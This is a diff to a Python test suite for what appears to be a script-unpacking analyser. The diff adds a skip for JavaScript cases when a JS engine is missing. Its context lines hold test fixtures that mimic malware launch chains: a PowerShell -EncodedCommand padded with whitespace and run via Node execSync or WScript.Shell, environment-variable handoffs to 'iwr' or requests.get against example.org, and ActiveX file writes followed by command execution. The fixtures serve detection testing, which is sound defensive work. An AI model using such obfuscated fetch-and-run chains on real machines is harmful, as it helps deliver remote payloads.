@@ -9,6 +9,7 @@ import sys
 import tempfile
 import unittest
 
+import unpack_javascript
 import unpack_source
 
 ROOT = Path(__file__).resolve().parent.parent
@@ -128,6 +129,11 @@ class CommandLines(unittest.TestCase):
             take(line)
 
 
+def needs_engine(case, name):
+    if name.endswith(".js") and not unpack_javascript.tool():
+        case.skipTest("tools/jsrun/build.py was not run")
+
+
 class Scripts(unittest.TestCase):
     def test_every_engine_hands_over(self):
         command = f"powershell -EncodedCommand {encoded(FETCH + ' ' * 3000)}"
@@ -135,6 +141,7 @@ class Scripts(unittest.TestCase):
                            (f"require('child_process').execSync('{command}')", "a.js"),
                            (f'CreateObject("WScript.Shell").Run "{command}"', "a.vbs")):
             with self.subTest(name=name):
+                needs_engine(self, name)
                 found = read(text, name)
                 self.assertEqual(layers(found), [("powershell", FETCH)])
                 self.assertIn("It goes on in code that it starts: command.ps1.", found.report("python")["about"]["text"])
@@ -179,6 +186,7 @@ class HandedOn(unittest.TestCase):
                 ('@echo off\r\nset "ZZ=http://example.org/v"\r\npowershell -c "iwr $env:ZZ"\r\n', "a.cmd"),
                 ('$env:ZZ="http://example.org/v"; powershell -c \'iwr $env:ZZ\'\n', "a.ps1")):
             with self.subTest(name=name):
+                needs_engine(self, name)
                 self.assertIn("http://example.org/v", did(self.after(text, name, "powershell"), "request"))
         script = "export ZZ=http://example.org/v; python3 -c \"import os,requests; requests.get(os.environ['ZZ'])\"\n"
         found = self.after(script, "a.sh", "python")
@@ -195,6 +203,7 @@ class HandedOn(unittest.TestCase):
                            ("var f = new ActiveXObject('Scripting.FileSystemObject').CreateTextFile('C:\\\\a\\\\u.txt'); "
                             f"f.Write('http://example.org/f'); f.Close(); new ActiveXObject('WScript.Shell').Run('{start}')", "a.js")):
             with self.subTest(name=name):
+                needs_engine(self, name)
                 self.assertIn("http://example.org/f", did(self.after(text, name, "powershell"), "request"))
 
 
